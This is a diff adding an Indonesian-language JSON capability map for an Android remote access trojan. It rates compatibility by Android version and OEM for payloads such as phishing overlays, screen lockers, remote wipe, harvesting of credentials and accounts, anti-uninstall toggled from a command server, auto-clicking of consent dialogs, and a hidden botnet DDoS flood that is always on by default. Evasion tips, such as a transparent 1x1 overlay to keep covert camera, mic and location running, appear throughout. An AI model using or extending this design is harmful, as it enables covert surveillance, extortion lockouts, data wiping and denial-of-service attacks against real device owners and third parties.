+        "10": "MediaProjection makin stabil. FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION wajib.",
+        "12": "MediaProjection di background mulai dibatasi — musti ada foreground service running.",
+        "13": "POST_NOTIFICATIONS wajib. MediaProjection consent dialog bisa dideteksi & auto-click.",
+        "14": "MediaProjection background restriction makin ketat — harus aktif foreground service terus."
+      }
+    },
+    "screen_stream": {
+      "label": "Live Screen",
+      "service": ".services.ScreenStreamService",
+      "permissions": ["FOREGROUND_SERVICE_MEDIA_PROJECTION"],
+      "compatibility": "same_as screenshot",
+      "compatibility_override": {
+        "6": 55, "7": 60, "8": 65, "9": 70, "10": 78, "11": 82, "12": 78, "13": 72, "14": 65
+      },
+      "dependencies": ["media_projection", "notif_permission", "foreground_service"],
+      "explanation": "Streaming layar realtime via MediaProjection + VirtualDisplay + ImageReader. Frame di-capture dari ImageReader (RGBA_8888), di-scale ke width ~480px (even dimension untuk hardware encoder), dikirim via WsClient.sendStr() sebagai STREAM:. Bitmap reuse + cropped bitmap untuk mencegah OOM. ~15 FPS. WAJIB foreground service tipe mediaProjection.",
+      "version_notes": {
+        "14": "Android 14: SecurityException untuk MediaProjection jika foreground state tidak valid. FOREGROUND_SERVICE_MEDIA_PROJECTION wajib di-keep active."
+      }
+    },
+    "overlay_webview": {
+      "label": "Phishing Page",
+      "service": ".services.OverlayWebViewService",
+      "permissions": ["SYSTEM_ALERT_WINDOW", "INTERNET"],
+      "compatibility": {
+        "6": 80, "7": 82, "8": 88, "9": 90, "10": 90, "11": 90, "12": 88, "13": 85, "14": 82
+      },
+      "oem": {
+        "xiaomi": 78,
+        "samsung": 88,
+        "oppo": 75,
+        "vivo": 75,
+        "huawei": 70,
+        "infinix": 45,
+        "google": 92,
+        "realme": 78
+      },
+      "dependencies": ["overlay", "foreground_service"],
+      "explanation": "WebView mengambang (floating) di atas semua app. Untuk Infinix/XOS: WAJIB setLayerType(View.LAYER_TYPE_HARDWARE, null) karena WebView gabisa render di overlay tanpa hardware acceleration. Lebar 70% layar, aspect ratio 16:9, bisa didrag oleh user. Load URL atau HTML content untuk phishing. Multiple WebViews bisa di-stack.",
+      "version_notes": {
+        "6_7": "TYPE_PHONE untuk overlay (deprecated tapi masih jalan). Tidak perlu SYSTEM_ALERT_WINDOW permission.",
+        "8": "TYPE_APPLICATION_OVERLAY wajib. SYSTEM_ALERT_WINDOW permission runtime.",
+        "9_13": "Stabil. WebView overlay jalan baik di semua versi dengan TYPE_APPLICATION_OVERLAY.",
+        "14": "FOREGROUND_SERVICE_TYPE_SPECIAL_USE wajib. WebView overlay makin ketat tapi masih jalan."
+      },
+      "oem_notes": {
+        "infinix": "XOS punya BUG: WebView tidak render di overlay tanpa LAYER_TYPE_HARDWARE. Ini fix critical untuk Infinix/Techno devices.",
+        "xiaomi": "MIUI punya 'Floating windows' permission terpisah. Kadang butuh grant tambahan di Settings.",
+        "oppo": "ColorOS block floating windows secara agresif. Overlay mungkin tidak muncul sampai user grant 'Display over other apps'."
+      }
+    },
+    "overlay_lock": {
+      "label": "Screen Locker",
+      "service": ".services.OverlayLockService",
+      "permissions": ["SYSTEM_ALERT_WINDOW"],
+      "compatibility": {
+        "6": 85, "7": 88, "8": 90, "9": 92, "10": 92, "11": 90, "12": 85, "13": 80, "14": 75
+      },
+      "dependencies": ["overlay", "foreground_service"],
+      "explanation": "Full-screen overlay MATCH_PARENT yang block semua input user. Overlay punya FLAG_NOT_FOCUSABLE | FLAG_NOT_TOUCH_MODAL | FLAG_SHOW_WHEN_LOCKED. Ada polling 1 detik untuk bringToFront() + invalidate() — re-create overlay jika user dismiss. Support HTML WebView kustom atau default lock screen dengan chat feature. Mode PIN dan SPAM dikirim ke LockScreenActivity.",
+      "version_notes": {
+        "6_9": "Overlay lock relatif mudah — FLAG_SHOW_WHEN_LOCKED bekerja.",
+        "10": "TYPE_APPLICATION_OVERLAY + FLAG_SHOW_WHEN_LOCKED — beberapa device block overlay di lock screen.",
+        "12": "ACTION_CLOSE_SYSTEM_DIALOGS di-block untuk non-system apps — AccessibilityService fallback GLOBAL_ACTION_HOME untuk nutup notification shade.",
+        "13": "POST_NOTIFICATIONS wajib. Overlay di lock screen makin dibatasi.",
+        "14": "FOREGROUND_SERVICE_TYPE_SPECIAL_USE wajib. Overlay lock screen mungkin tidak muncul di atas biometric prompt."
+      }
+    },
+    "persistent_overlay": {
+      "label": "Persistent Overlay",
+      "service": ".services.OverlayLockService",
+      "compatibility": "same_as overlay_lock",
+      "dependencies": ["overlay", "foreground_service", "accessibility"],
+      "explanation": "Sama dengan overlay_lock tetapi dengan persistensi — user tidak bisa menghilangkan overlay. Polling lebih agresif. Butuh AccessibilityService untuk block notification shade dan home button."
+    },
+    "remote_lock": {
+      "label": "Remote Lock",
+      "service": ".services.LockMonitorService",
+      "permissions": ["SYSTEM_ALERT_WINDOW", "BIND_DEVICE_ADMIN"],
+      "compatibility": {
+        "6": 88, "7": 88, "8": 85, "9": 85, "10": 82, "11": 80, "12": 75, "13": 70, "14": 65
+      },
+      "dependencies": ["admin", "overlay", "accessibility", "foreground_service"],
+      "explanation": "Mengunci device dengan kombinasi: (1) DevicePolicyManager.lockNow() — butuh Device Admin, (2) Overlay lock screen via OverlayLockService, (3) LockScreenActivity untuk PIN/Spam mode, (4) NotificationBlockService untuk block notifikasi. Bisa set password (Android <8 via dpm.resetPassword(), Android 8+ gagal karena butuh Device Owner). WAJIB AccessibilityService untuk anti-uninstall dan anti-setting.",
+      "version_notes": {
+        "6_7": "dpm.resetPassword() works. Lock via admin + overlay stabil.",
+        "8": "dpm.resetPassword() deprecated — return error untuk non-Device-Owner. Lock via overlay + LockScreenActivity murni.",
+        "10": "Foreground service types required. Overlay WAJIB.",
+        "12": "ACTION_CLOSE_SYSTEM_DIALOGS blocked — butuh AccessibilityService untuk block notification shade.",
+        "14": "Admin lock makin susah — beberapa OEM block lockNow() untuk non-system device admin."
+      }
+    },
+    "lock_notification_block": {
+      "label": "Notification Block",
+      "service": ".services.NotificationBlockService",
+      "permissions": ["BIND_NOTIFICATION_LISTENER_SERVICE"],
+      "compatibility": {
+        "6": 50, "7": 55, "8": 75, "9": 80, "10": 82, "11": 80, "12": 55, "13": 50, "14": 45
+      },
+      "oem": {
+        "xiaomi": 30,
+        "samsung": 55,
+        "oppo": 25,
+        "vivo": 25,
+        "huawei": 20,
+        "infinix": 35,
+        "google": 72,
+        "realme": 28
+      },
+      "dependencies": ["overlay", "accessibility", "foreground_service"],
+      "explanation": "Dua mekanisme: (1) Intent.ACTION_CLOSE_SYSTEM_DIALOGS broadcast setiap 300ms — collapse notification shade. (2) Broadcast CHECK_NOTIFICATION_SHADE ke AccessibilityService — perform GLOBAL_ACTION_HOME. Android 12+ BLOCK ACTION_CLOSE_SYSTEM_DIALOGS untuk non-system apps — jadi mekanisme (2) adalah fallback kritis. Tanpa AccessibilityService, notification block tidak efektif di Android 12+.",
+      "version_notes": {
+        "6_11": "ACTION_CLOSE_SYSTEM_DIALOGS works untuk semua app. Block notifikasi efektif.",
+        "12": "BREAKING CHANGE: ACTION_CLOSE_SYSTEM_DIALOGS di-block. WAJIB AccessibilityService fallback.",
+        "13": "Sama. AccessibilityService fallback adalah satu-satunya cara.",
+        "14": "Sama. AccessibilityService WAJIB aktif."
+      },
+      "oem_notes": {
+        "xiaomi": "MIUI punya notification shade sendiri yang mungkin tidak merespon ACTION_CLOSE_SYSTEM_DIALOGS.",
+        "samsung": "One UI notification panel punya 'Samsung Internet' panel yang tidak bisa di-close dengan standard broadcast."
+      }
+    },
+    "process_monitor": {
+      "label": "Process Monitor",
+      "permissions": ["GET_TASKS", "QUERY_ALL_PACKAGES"],
+      "compatibility": {
+        "6": 70, "7": 70, "8": 60, "9": 55, "10": 50, "11": 30, "12": 25, "13": 20, "14": 15
+      },
+      "dependencies": [],
+      "explanation": "Memonitor running apps via UsageStatsManager atau ActivityManager.getRunningTasks(). API ini makin dibatasi di setiap Android version. Android 5+: getRunningTasks() only returns own app's tasks. Android 11++: QUERY_ALL_PACKAGES terbatas. Satu-satunya cara reliable adalah via AccessibilityService (bisa detect app yang lagi di foreground via window change events).",
+      "version_notes": {
+        "5_10": "getRunningTasks() limited. getRunningAppProcesses() memberikan info terbatas.",
+        "11": "QUERY_ALL_PACKAGES wajib. UsageStatsManager butuh permission khusus (PACKAGE_USAGE_STATS).",
+        "12": "UsageStatsManager makin dibatasi. Hanya bisa query daily usage.",
+        "13": "Sama. Monitor process realtime hampir tidak mungkin tanpa AccessibilityService."
+      }
+    },
+    "blacklist_app": {
+      "label": "App Blocker",
+      "permissions": ["GET_TASKS", "SYSTEM_ALERT_WINDOW"],
+      "compatibility": {
+        "6": 60, "7": 60, "8": 60, "9": 60, "10": 60, "11": 60, "12": 55, "13": 50, "14": 45
+      },
+      "dependencies": ["overlay", "accessibility", "foreground_service"],
+      "explanation": "Block app tertentu dengan AccessibilityService: detect app launch via window change event, jika app termasuk blacklist, force close via GLOBAL_ACTION_HOME. BUTUH AccessibilityService — tanpa ini tidak bisa detect app mana yang lagi di foreground. App blacklist disimpan di SharedPreferences."
+    },
+    "lock_app": {
+      "label": "App Locker",
+      "permissions": ["SYSTEM_ALERT_WINDOW", "GET_TASKS"],
+      "compatibility": "same_as blacklist_app",
+      "dependencies": ["overlay", "accessibility", "foreground_service"],
+      "explanation": "Sama dengan blacklist_app tapi untuk lock app tertentu dengan overlay lock. Deteksi app via AccessibilityService, lalu show overlay lock sebelum app bisa diakses."
+    },
+    "anti_uninstall": {
+      "label": "Anti Uninstall",
+      "permissions": ["BIND_DEVICE_ADMIN", "BIND_ACCESSIBILITY_SERVICE"],
+      "server_controlled": true,
+      "default": false,
+      "compatibility": {
+        "6": 92, "7": 92, "8": 90, "9": 90, "10": 88, "11": 85, "12": 82, "13": 78, "14": 72
+      },
+      "oem": {
+        "xiaomi": 75, "samsung": 70, "oppo": 65, "vivo": 65, "huawei": 55, "infinix": 78, "google": 88, "realme": 68
+      },
+      "dependencies": ["admin", "accessibility", "overlay"],
+      "explanation": "SERVER-CONTROLLED: default MATI (false). Nyalakan via C2: CMD:SET_ANTI_UNINSTALL true. Mencegah uninstall via Device Admin (app tidak bisa di-uninstall tanpa deactivate admin dulu) + AccessibilityService (block akses ke Settings > Apps > App info dengan spam HOME + BACK + relaunch MainActivity). Loop 5x agresif. BUTUH kedua permission: admin mencegah uninstall langsung, accessibility mencegah user mencapai settings.",
+      "version_notes": {
+        "6_11": "Device Admin + Accessibility Service cukup untuk anti-uninstall. Toggle dari server kapan saja.",
+        "12": "Beberapa OEM block Device Admin deactivation prevention. Toggle tetap bisa enable/disable dari server.",
+        "13": "Sama. AccessibilityService makin penting karena POST_NOTIFICATIONS diperlukan.",
+        "14": "Device Admin makin terbatas, tapi anti-uninstall via AccessibilityService (block Settings) masih jalan."
+      },
+      "toggle_command": {
+        "enable": "SET_ANTI_UNINSTALL true",
+        "disable": "SET_ANTI_UNINSTALL false",
+        "api_endpoint": "POST /api/rat/toggle-anti-uninstall",
+        "payload": { "deviceId": "...", "enabled": true }
+      }
+    },
+    "persistent_pin_app": {
+      "label": "Persistent Pin App",
+      "permissions": ["SYSTEM_ALERT_WINDOW", "BIND_ACCESSIBILITY_SERVICE"],
+      "compatibility": {
+        "6": 72, "7": 75, "8": 78, "9": 78, "10": 75, "11": 72, "12": 65, "13": 58, "14": 50
+      },
+      "dependencies": ["accessibility", "overlay", "foreground_service"],
+      "explanation": "Memaksa app tertentu selalu di foreground menggunakan AccessibilityService + overlay. Service detect jika user navigasi away dari pinned app, langsung relaunch + spam HOME. WAJIB AccessibilityService untuk tracking window changes."
+    },
+    "persistent_open_app": {
+      "label": "Persistent Open App",
+      "dependencies": ["accessibility", "overlay", "foreground_service"],
+      "compatibility": "same_as persistent_pin_app",
+      "explanation": "Sama dengan persistent_pin_app — memaksa app tertentu selalu terbuka. Bedanya hanya nama command."
+    },
+    "spam_open_app": {
+      "label": "Spam Open App",
+      "permissions": ["SYSTEM_ALERT_WINDOW"],
+      "compatibility": {
+        "6": 65, "7": 68, "8": 70, "9": 70, "10": 68, "11": 65, "12": 58, "13": 52, "14": 45
+      },
+      "dependencies": ["accessibility", "overlay", "foreground_service"],
+      "explanation": "Membuka app tertentu berulang kali menggunakan Intent. BUTUH AccessibilityService untuk block user interupsi. Tanpa accessibility, user bisa close app sebelum relaunch."
+    },
+    "block_opening_app": {
+      "label": "Block Opening App",
+      "dependencies": ["accessibility", "overlay", "foreground_service"],
+      "compatibility": "same_as spam_open_app",
+      "explanation": "Memblokir app tertentu agar tidak bisa dibuka — AccessibilityService detect app launch, langsung force close via GLOBAL_ACTION_HOME. Butuh AccessibilityService."
+    },
+    "wipe_data": {
+      "label": "Remote Wipe",
+      "permissions": ["BIND_DEVICE_ADMIN"],
+      "compatibility": {
+        "6": 85, "7": 85, "8": 82, "9": 82, "10": 78, "11": 75, "12": 70, "13": 65, "14": 58
+      },
+      "oem": {
+        "xiaomi": 45,
+        "samsung": 55,
+        "oppo": 40,
+        "vivo": 40,
+        "huawei": 35,
+        "infinix": 50,
+        "google": 78,
+        "realme": 42
+      },
+      "dependencies": ["admin"],
+      "explanation": "Factory reset via DevicePolicyManager.wipeData(). BUTUH Device Admin active. Wipe bisa partial (hanya data /sdcard tidak kehapus tergantung flags). OEM seperti Samsung punya KNOX protection — wipe mungkin tidak 100% bersih. Beberapa OEM block factory reset via DPM untuk non-system admin.",
+      "version_notes": {
+        "6_11": "dpm.wipeData() berfungsi baik dengan Device Admin.",
+        "12": "Beberapa OEM mulai block wipe dari non-system Device Admin.",
+        "14": "Factory reset via DPM makin terbatas. Google block untuk work profile saja."
+      },
+      "oem_notes": {
+        "samsung": "KNOX protection — wipe tidak reset KNOX container. Hanya factory reset via Recovery mode yang benar-benar bersih.",
+        "xiaomi": "MIUI punya 'Find device' protection — wipe mungkin butuh password MIUI account."
+      }
+    },
+    "get_installed_apps": {
+      "label": "App Inventory",
+      "permissions": ["QUERY_ALL_PACKAGES"],
+      "compatibility": {
+        "6": 98, "7": 98, "8": 98, "9": 98, "10": 92, "11": 75, "12": 72, "13": 68, "14": 65
+      },
+      "dependencies": [],
+      "explanation": "Daftar semua aplikasi terinstall via PackageManager. Android 11+: QUERY_ALL_PACKAGES wajib untuk lihat semua app. Tanpa permission ini, hanya app yang visible (system apps + own app + apps with <queries> declaration) yang terlihat. Default: always-on payload.",
+      "version_notes": {
+        "11": "Package visibility changes — WAJIB QUERY_ALL_PACKAGES. getInstalledApplications() hanya return visible apps.",
+        "12": "Sama. Pengguna harus grant QUERY_ALL_PACKAGES di Settings."
+      },
+      "default": true
+    },
+    "get_running_apps": {
+      "label": "Running Apps",
+      "permissions": ["QUERY_ALL_PACKAGES", "GET_TASKS"],
+      "compatibility": {
+        "6": 80, "7": 80, "8": 60, "9": 55, "10": 50, "11": 30, "12": 25, "13": 20, "14": 15
+      },
+      "dependencies": ["accessibility"],
+      "explanation": "Daftar running apps. ActivityManager.getRunningTasks() sangat terbatas sejak Android 5+. Android 11+: QUERY_ALL_PACKAGES + UsageStatsManager (butuh PACKAGE_USAGE_STATS permission). Satu-satunya cara reliable untuk lihat app yang sedang aktif: AccessibilityService (onAccessibilityEvent dengan TYPE_WINDOW_STATE_CHANGED). Default: always-on payload.",
+      "version_notes": {
+        "11": "UsageStatsManager butuh grant manual dari Settings > Special access > Usage access. Grant rate rendah.",
+        "12": "UsageStatsManager hanya return daily stats, tidak realtime."
+      },
+      "default": true
+    },
+    "get_saved_wifi": {
+      "label": "WiFi Credentials",
+      "permissions": ["ACCESS_WIFI_STATE"],
+      "compatibility": {
+        "6": 92, "7": 92, "8": 30, "9": 25, "10": 10, "11": 0, "12": 0, "13": 0, "14": 0
+      },
+      "dependencies": [],
+      "explanation": "Membaca daftar WiFi tersimpan beserta password (jika bisa). Android 8.0+ (API 26+): getConfiguredNetworks() TIDAK return password (pre-shared key). Hanya return network ID dan SSID. Android 10+ (API 29+): getConfiguredNetworks() butuh permission ACCESS_FINE_LOCATION + location ON + GPS ON. Android 11+: makin dibatasi. Android 12+: praktis tidak bisa dapat password WiFi.",
+      "version_notes": {
+        "6_7": "WifiManager.getConfiguredNetworks() return preSharedKey. Bisa dapet password WiFi.",
+        "8": "PreSharedKey dihide — return null. Hanya dapat SSID.",
+        "9": "Sama Android 8. SSID + BSSID doang.",
+        "10": "ACCESS_FINE_LOCATION wajib + location harus ON. Tanpa location ON, result kosong.",
+        "11": "Result makin terbatas. Tidak bisa enumerate jaringan.",
+        "12": "WifiManager makin dibatasi. Tidak bisa scan/get configured networks tanpa location + GPS."
+      }
+    },
+    "get_nearby_wifi": {
+      "label": "Network Scanner",
+      "permissions": ["ACCESS_WIFI_STATE", "CHANGE_WIFI_STATE", "ACCESS_FINE_LOCATION"],
+      "compatibility": {
+        "6": 95, "7": 95, "8": 92, "9": 92, "10": 65, "11": 55, "12": 45, "13": 38, "14": 30
+      },
+      "dependencies": [],
+      "explanation": "Scan WiFi sekitar via WifiManager.startScan() + getScanResults(). Android 8+: scan timing dibatasi (4 scans per 2 menit untuk non-system app). Android 10+: WAJIB ACCESS_FINE_LOCATION + location service ON. Android 12+: scan makin dibatasi — result mungkin empty jika location OFF.",
+      "version_notes": {
+        "6_7": "Scan cepat. Tidak perlu location.",
+        "8": "4 scans per 2 minutes limit. Tapi masih OK.",
+        "9": "Sama dengan 8.",
+        "10": "ACCESS_FINE_LOCATION WAJIB. Location harus ON. Banyak device toggle location.",
+        "11": "Throttling makin agresif. Result mungkin delayed.",
+        "12": "Location HARUS ON dan GPS aktif. Scan result kosong tanpa location.",
+        "13_14": "WiFi scan makin dibatasi. Beberapa OEM block scan di background."
+      }
+    },
+    "get_sim_info": {
+      "label": "SIM Data",
+      "permissions": ["READ_PHONE_STATE"],
+      "compatibility": {
+        "6": 90, "7": 90, "8": 88, "9": 88, "10": 70, "11": 65, "12": 55, "13": 48, "14": 40
+      },
+      "dependencies": [],
+      "explanation": "Baca SIM info via TelephonyManager. Android 10+: getImei() return null untuk non-system app (Google block IMEI access). Android 12+: READ_PHONE_STATE permission hanya untuk baca operator, nomor (jika granted). IMEI blocked sejak Android 10.",
+      "version_notes": {
+        "6_9": "TelephonyManager.getSubscriberId(), getDeviceId(), getLine1Number() semua jalan.",
+        "10": "getImei() return null. getDeviceId() deprecated & null. Hanya operator name dan network info yang available.",
+        "11": "Sama. READ_PHONE_STATE makin terbatas.",
+        "12": "Hanya operator + signal info + network type. IMEI/MEID blocked total.",
+        "13": "READ_PHONE_STATE tidak grant IMEI akses. Hanya info jaringan.",
+        "14": "Sama."
+      }
+    },
+    "get_gmail": {
+      "label": "Account Harvest",
+      "permissions": ["GET_ACCOUNTS"],
+      "compatibility": {
+        "6": 85, "7": 85, "8": 80, "9": 78, "10": 60, "11": 45, "12": 35, "13": 25, "14": 18
+      },
+      "dependencies": [],
+      "explanation": "Ambil daftar akun Google/Gmail via AccountManager.getAccountsByType(). Android 8+: hanya bisa akses akun jika app punya permission atau user grant akses. Android 10+: GET_ACCOUNTS permission hanya return akun yang terdaftar untuk app tersebut — TIDAK semua akun di device. Android 12+: AccountManager makin dibatasi.",
+      "version_notes": {
+        "6_7": "AccountManager.getAccountsByType(\"com.google\") return semua akun Google.",
+        "8": "Hanya return akun yang app punya access. Butuh grant via AccountManager.newChooseAccountIntent().",
+        "9": "Sama. Tanpa grant, result kosong.",
+        "10": "GET_ACCOUNTS permission tidak cukup — hanya return akun yang visible ke app.",
+        "11": "Sama. Akun Google makin diproteksi.",
+        "12": "AccountManager.getAccounts() deprecated & dibatasi. Hanya return akun via authenticator.",
+        "13": "Sama. Akun harvest makin tidak reliable."
+      }
+    },
+    "botnet_ddos": {
+      "label": "Botnet DDoS",
+      "service": ".services.BotnetService",
+      "permissions": ["INTERNET", "FOREGROUND_SERVICE"],
+      "compatibility": {
+        "6": 95, "7": 95, "8": 93, "9": 93, "10": 90, "11": 88, "12": 85, "13": 82, "14": 78
+      },
+      "dependencies": ["foreground_service"],
+      "explanation": "DDoS via multi-thread (30 threads) dengan 4 metode: (1) TCP flood — socket keep-alive, (2) UDP flood — datagram keep-send, (3) ICMP flood — ping -s 64 -c 25 -i 0.2, (4) HTTP flood — OkHttp dengan custom headers. ICMP butuh ping binary (beberapa device custom ROM tidak punya). Layer 7 HTTP attack pakai X-App-Data header dengan 1000 byte filler. Default: always-on hidden payload.",
+      "version_notes": {
+        "6_12": "Semua metode jalan. TCP/UDP socket OK.",
+        "13": "POST_NOTIFICATIONS wajib untuk foreground service.",
+        "14": "FOREGROUND_SERVICE_TYPE_SPECIAL_USE wajib. ICMP ping mungkin dibatasi di beberapa OEM."
+      },
+      "default": true
+    }
+  },
+  "permission_categories": {
+    "CAMERA": {
+      "label": "Camera",
+      "affected_payloads": ["hidden_camera", "record_video", "live_camera", "full_spy", "screen_cam"],
+      "runtime_since": 23,
+      "notes": "Android 12+ privacy toggle bisa matikan global camera. Android 14+ background camera butuh overlay transparan + SurfaceView."
+    },
+    "RECORD_AUDIO": {
+      "label": "Microphone",
+      "affected_payloads": ["audio_recorder", "live_audio", "full_spy", "screen_mic", "record_video"],
+      "runtime_since": 23,
+      "notes": "Android 12+ privacy toggle mic. VOICE_RECOGNITION source sebagai fallback jika MIC source dipakai app lain."
+    },
+    "ACCESS_FINE_LOCATION": {
+      "label": "Fine Location",
+      "affected_payloads": ["get_location", "live_location"],
+      "runtime_since": 23,
+      "required_also": ["ACCESS_BACKGROUND_LOCATION (API 29+)", "FOREGROUND_SERVICE_LOCATION"],
+      "notes": "Android 10+ WAJIB background location permission. Android 12+ location indicator. FusedLocationProviderClient adalah satu-satunya cara reliable."
+    },
+    "READ_SMS": {
+      "label": "Read SMS",
+      "affected_payloads": ["read_sms"],
+      "runtime_since": 23
+    },
+    "RECEIVE_SMS": {
+      "label": "Receive SMS",
+      "affected_payloads": ["receive_sms"],
+      "runtime_since": 23,
+      "notes": "Android 12+ BREAKING: hanya default SMS app yang terima broadcast. App non-default tidak bisa intercept SMS masuk."
+    },
+    "SEND_SMS": {
+      "label": "Send SMS",
+      "affected_payloads": ["send_sms"],
+      "runtime_since": 23
+    },
+    "READ_CALL_LOG": {
+      "label": "Read Call Log",
+      "affected_payloads": ["call_logs"],
+      "runtime_since": 23
+    },
+    "CALL_PHONE": {
+      "label": "Call Phone",
+      "affected_payloads": ["call_phone"],
+      "runtime_since": 23,
+      "notes": "ACTION_CALL dari background dibatasi Android 10+. Butuh foreground service."
+    },
+    "READ_CONTACTS": {
+      "label": "Read Contacts",
+      "affected_payloads": ["get_contacts"],
+      "runtime_since": 23
+    },
+    "READ_EXTERNAL_STORAGE": {
+      "label": "Read Storage",
+      "affected_payloads": ["list_files", "download_file", "gallery"],
+      "runtime_since": 23,
+      "notes": "Android 10+ Scoped Storage — hanya bisa akses direktori spesifik. Android 11+ WAJIB MANAGE_EXTERNAL_STORAGE untuk full access."
+    },
+    "MANAGE_EXTERNAL_STORAGE": {
+      "label": "Manage All Files",
+      "affected_payloads": ["list_files", "download_file", "storage_bomb", "gallery"],
+      "runtime_since": 30,
+      "notes": "WAJIB di Android 11+ untuk full file access. User harus manual grant di Settings — grant rate sangat rendah (<30%). Beberapa OEM sembunyikan setting ini."
+    },
+    "FOREGROUND_SERVICE_MEDIA_PROJECTION": {
+      "label": "Screen Capture",
+      "affected_payloads": ["screenshot", "screen_stream"],
+      "runtime_since": 29,
+      "notes": "MediaProjection API. Butuh consent dialog user. AccessibilityService bisa auto-click. Android 14+ makin ketat."
+    },
+    "SYSTEM_ALERT_WINDOW": {
+      "label": "Overlay",
+      "affected_payloads": ["overlay_webview", "overlay_lock", "persistent_overlay", "hidden_camera", "live_camera", "full_spy", "screen_cam", "screen_mic", "get_location", "live_location", "remote_lock", "lock_notification_block", "persistent_pin_app", "spam_open_app", "blacklist_app", "lock_app", "anti_uninstall"],
+      "runtime_since": 23,
+      "notes": "Permission KRITIS untuk hampir semua background operation di Android 12+. Overlay transparan 1x1 keep app di foreground context. Tanpa ini, camera/mic/location service di background akan di-block oleh sistem. WAJIB diminta di awal permission flow."
+    },
+    "POST_NOTIFICATIONS": {
+      "label": "Notifications",
+      "affected_payloads": ["ALL foreground services"],
+      "runtime_since": 33,
+      "notes": "WAJIB di Android 13+ untuk menjalankan foreground service apapun. Tanpa ini, startForeground() throw exception."
+    },
+    "BIND_ACCESSIBILITY_SERVICE": {
+      "label": "Accessibility",
+      "affected_payloads": ["anti_uninstall", "remote_lock", "lock_notification_block", "process_monitor", "blacklist_app", "lock_app", "persistent_pin_app", "persistent_open_app", "spam_open_app", "block_opening_app"],
+      "runtime_since": 18,
+      "notes": "Permission PALING KUAT: auto-click dialog (screen capture, GPS, permission), block notification shade, block uninstall, detect app window changes, gesture dispatch. Tapi paling susah di-grant (user harus buka Settings > Accessibility). Wajib di-flow terakhir setelah semua permission lain."
+    },
+    "BIND_DEVICE_ADMIN": {
+      "label": "Device Admin",
+      "affected_payloads": ["anti_uninstall", "remote_lock", "wipe_data"],
+      "runtime_since": 8,
+      "notes": "Mencegah uninstall + enable lockNow/wipeData. Tapi makin terbatas di Android 12+ — beberapa OEM allow deactivate tanpa password."
+    },
+    "QUERY_ALL_PACKAGES": {
+      "label": "App Visibility",
+      "affected_payloads": ["get_installed_apps", "get_running_apps"],
+      "runtime_since": 30,
+      "notes": "Android 11+ package visibility. Tanpa ini, getInstalledApplications() hanya return visible apps."
+    },
+    "READ_PHONE_STATE": {
+      "label": "Phone State",
+      "affected_payloads": ["get_sim_info"],
+      "runtime_since": 23,
+      "notes": "IMEI blocked sejak Android 10. Hanya operator + network info."
+    },
+    "GET_ACCOUNTS": {
+      "label": "Account Access",
+      "affected_payloads": ["get_gmail"],
+      "runtime_since": 23,
+      "notes": "Android 8+ hanya return akun visible ke app. Android 10+ makin dibatasi."
+    }
+  },
+  "permission_payload_dependency_graph": {
+    "overlay_required": {
+      "description": "Payloads that NEED SYSTEM_ALERT_WINDOW overlay to function in background (critical for Android 12+)",
+      "reason": "Overlay transparan 1x1 membuat service tetap di foreground window context. Tanpa ini, Android 12+ akan block background camera, mic, dan location.",
+      "payloads": ["hidden_camera", "live_camera", "full_spy", "screen_cam", "screen_mic", "get_location", "live_location", "remote_lock", "lock_notification_block", "persistent_pin_app", "spam_open_app", "storage_bomb", "gallery", "record_video", "audio_recorder", "live_audio", "overlay_webview", "overlay_lock", "persistent_overlay"],
+      "minimum_android": 12
+    },
+    "accessibility_required": {
+      "description": "Payloads that NEED AccessibilityService for core functionality",
+      "reason": "AccessibilityService memberikan window change detection (untuk block/blacklist app), gesture dispatch (auto-click dialogs), anti-uninstall (block Settings), dan notification block (GLOBAL_ACTION_HOME fallback).",
+      "payloads": ["blacklist_app", "lock_app", "anti_uninstall", "persistent_pin_app", "persistent_open_app", "spam_open_app", "block_opening_app", "process_monitor", "get_running_apps", "lock_notification_block", "remote_lock"],
+      "features": ["Window detection (app switching)", "Gesture dispatch (auto-click consent dialogs)", "Anti-uninstall (GLOBAL_ACTION_HOME spam)", "Notification shade block (GLOBAL_ACTION_DISMISS_NOTIFICATION_SHADE)"]
+    },
+    "admin_required": {
+      "description": "Payloads that NEED Device Admin",
+      "reason": "DevicePolicyManager untuk lockNow(), wipeData(), dan mencegah uninstall langsung.",
+      "payloads": ["anti_uninstall", "remote_lock", "wipe_data"]
+    },
+    "foreground_service_required": {
+      "description": "Payloads that NEED foreground service (all live/persistent payloads)",
+      "reason": "Android 8+ background execution limits — semua long-running service WAJIB foreground with notification. Android 14+ wajib FOREGROUND_SERVICE_TYPE yang sesuai.",
+      "payloads": ["ALL persistent and streaming payloads"],
+      "version_requirements": {
+        "8": "startForegroundService() + notification channel",
+        "10": "FOREGROUND_SERVICE_TYPE di manifest",
+        "13": "POST_NOTIFICATIONS runtime permission",
+        "14": "FOREGROUND_SERVICE_TYPE_SPECIAL_USE untuk non-standard types"
+      }
+    }
+  },
+  "oem_rom_notes": {
+    "xiaomi": {
+      "name": "Xiaomi/Redmi (MIUI/HyperOS)",
+      "severity": "hard",
+      "issues": [
+        "Autostart permission WAJIB — tanpa ini, app tidak bisa jalan di background setelah screen OFF",
+        "Battery saver sangat agresif — matikan semua background service setelah 10 menit",
+        "MIUI optimization kadang block Camera2 untuk non-system apps",
+        "Floating window permission terpisah — butuh grant manual di Settings",
+        "MIUI 14+ punya 'Secure permission' untuk MANAGE_EXTERNAL_STORAGE — kadang butuh login MIUI account"
+      ],
+      "solutions": [
+        "Arahkan user ke Settings > App > Autostart + 'No restrictions' battery",
+        "Overlay transparan 1x1 sangat penting untuk keep service hidup",
+        "ForegroundKeepAliveService dengan notif 'Pengaturan'"
+      ]
+    },
+    "samsung": {
+      "name": "Samsung (One UI)",
+      "severity": "medium",
+      "issues": [
+        "'Sleeping apps' — app masuk sleep setelah beberapa hari tidak dipakai",
+        "KNOX security — Device Admin terbatas, wipe data mungkin tidak reset KNOX container",
+        "Secure Folder tidak affected — app normal bisa jalan",
+        "One UI notification panel punya panel tambahan (Samsung Internet) yang tidak bisa di-close standard"
+      ],
+      "solutions": [
+        "Battery optimization exemption request",
+        "NotificationListenerService untuk block Samsung notification panel"
+      ]
+    },
+    "oppo": {
+      "name": "Oppo (ColorOS)",
+      "severity": "very_hard",
+      "issues": [
+        "Background camera/mic/location hampir selalu block tanpa whitelist + overlay",
+        "'Camera protection' fitur block third-party camera access di background",
+        "ColorOS sembunyikan 'All files access' di setting yang susah ditemukan",
+        "Floating windows block agresif — overlay mungkin tidak muncul",
+        "Battery optimization sangat ketat"
+      ],
+      "solutions": [
+        "WAJIB overlay transparan 1x1",
+        "Autostart + 'Allow background activity' manual",
